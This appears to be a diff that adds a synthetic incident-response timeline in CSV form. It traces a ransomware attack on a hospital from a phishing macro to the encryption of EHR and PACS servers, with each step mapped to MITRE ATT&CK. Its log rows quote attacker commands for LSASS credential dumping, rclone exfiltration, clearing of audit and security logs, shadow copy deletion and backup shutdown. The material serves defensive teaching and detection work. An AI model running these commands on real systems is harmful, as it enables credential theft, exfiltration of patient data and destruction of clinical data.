@@ -1,0 +1,25 @@
+Timestamp,Host,User,EventID_or_Source,Process,Detail,Description,MITRE_Tactic,MITRE_Technique
+2026-11-18T07:42:00Z,NURSE-WS02,nurse.kim,Email,OUTLOOK.EXE,From: hr-roster@staurelia-payroll.example Subject: Updated ward roster,Phishing email with macro document delivered,Initial Access,T1566.001
+2026-11-18T07:48:00Z,NURSE-WS02,nurse.kim,4688,WINWORD.EXE,WINWORD.EXE Ward_Roster_Dec.docm,User opens the attachment and enables macros,Execution,T1204.002
+2026-11-18T07:49:00Z,NURSE-WS02,nurse.kim,4688,powershell.exe,powershell -nop -w hidden -enc <base64>,Macro launches hidden encoded PowerShell,Execution,T1059.001
+2026-11-18T07:50:00Z,NURSE-WS02,nurse.kim,DNS,powershell.exe,query cdn-staurelia-update.example -> 198.51.100.23,Payload downloaded from attacker server,Command and Control,T1105
+2026-11-18T07:52:00Z,NURSE-WS02,nurse.kim,4698,schtasks.exe,schtasks /create /tn WardSync /tr C:\Users\Public\wsync.exe /sc onlogon,Persistence through scheduled task,Persistence,T1053.005
+2026-11-18T07:57:00Z,NURSE-WS02,nurse.kim,4688,rundll32.exe,rundll32 comsvcs.dll MiniDump <lsass pid>,Credential dumping from LSASS memory,Credential Access,T1003.001
+2026-11-18T08:04:00Z,NURSE-WS02,nurse.kim,4688,net.exe,"net group ""Domain Admins"" /domain",Enumeration of privileged groups,Discovery,T1069.002
+2026-11-18T08:06:00Z,NURSE-WS02,nurse.kim,4688,nltest.exe,nltest /dclist:staurelia.local,Domain controller discovery,Discovery,T1018
+2026-11-18T08:13:00Z,NURSE-WS02,nurse.kim,4688,adfind.exe,adfind -f objectcategory=computer,"Hospital server enumeration (EHR, PACS, LIS)",Discovery,T1087.002
+2026-11-18T08:37:00Z,EHR-SRV01,it.admin,4624,-,LogonType 10 from 10.20.3.57 (NURSE-WS02),RDP to EHR server with stolen admin credentials,Lateral Movement,T1021.001
+2026-11-18T08:40:00Z,EHR-SRV01,it.admin,4688,cmd.exe,net share,Share discovery on EHR server,Discovery,T1135
+2026-11-18T08:46:00Z,PACS-SRV01,it.admin,4624,-,LogonType 3 from 10.20.1.15 (EHR-SRV01),SMB logon to PACS imaging server,Lateral Movement,T1021.002
+2026-11-18T08:52:00Z,PACS-SRV01,it.admin,4688,rclone.exe,rclone copy D:\PACS\Studies remote:exfil --max-age 30d,Imaging studies exfiltrated before encryption,Exfiltration,T1567.002
+2026-11-18T09:17:00Z,PACS-SRV01,it.admin,4719,auditpol.exe,auditpol /clear /y,Audit policy cleared to hide activity,Defense Evasion,T1562.002
+2026-11-18T09:19:00Z,PACS-SRV01,it.admin,1102,wevtutil.exe,wevtutil cl Security,Security log cleared,Defense Evasion,T1070.001
+2026-11-18T09:21:00Z,PACS-SRV01,it.admin,4688,vssadmin.exe,vssadmin delete shadows /all /quiet,Shadow copies deleted to prevent recovery,Impact,T1490
+2026-11-18T09:22:00Z,EHR-SRV01,it.admin,4688,vssadmin.exe,vssadmin delete shadows /all /quiet,Shadow copies deleted on EHR server,Impact,T1490
+2026-11-18T09:24:00Z,BACKUP01,it.admin,4688,net.exe,"net stop ""Backup Agent"" /y",Backup service stopped,Impact,T1489
+2026-11-18T09:27:00Z,PACS-SRV01,it.admin,4688,locker.exe,locker.exe --path D:\PACS --ext .stalock,Encryption of PACS image store begins,Impact,T1486
+2026-11-18T09:28:00Z,PACS-SRV01,it.admin,4663,locker.exe,"D:\PACS\Studies\*.dcm -> *.dcm.stalock (2,400 files/min)",Mass file modification,Impact,T1486
+2026-11-18T09:30:00Z,EHR-SRV01,it.admin,4688,locker.exe,locker.exe --path E:\EHRData --ext .stalock,Encryption of EHR data volume,Impact,T1486
+2026-11-18T09:32:00Z,PACS-SRV01,it.admin,File,locker.exe,README_STALOCK.txt created in every folder,Ransom note dropped,Impact,T1486
+2026-11-18T09:40:00Z,RADIOLOGY-WS01,dr.patel,Helpdesk,-,Ticket: cannot open CT images for trauma patient,Clinical impact: radiology cannot load images,Impact,T1486
+2026-11-18T09:47:00Z,EHR-SRV01,-,Monitoring,-,EHR application health check failed,"Clinical impact: EHR unavailable, wards switch to paper",Impact,T1486
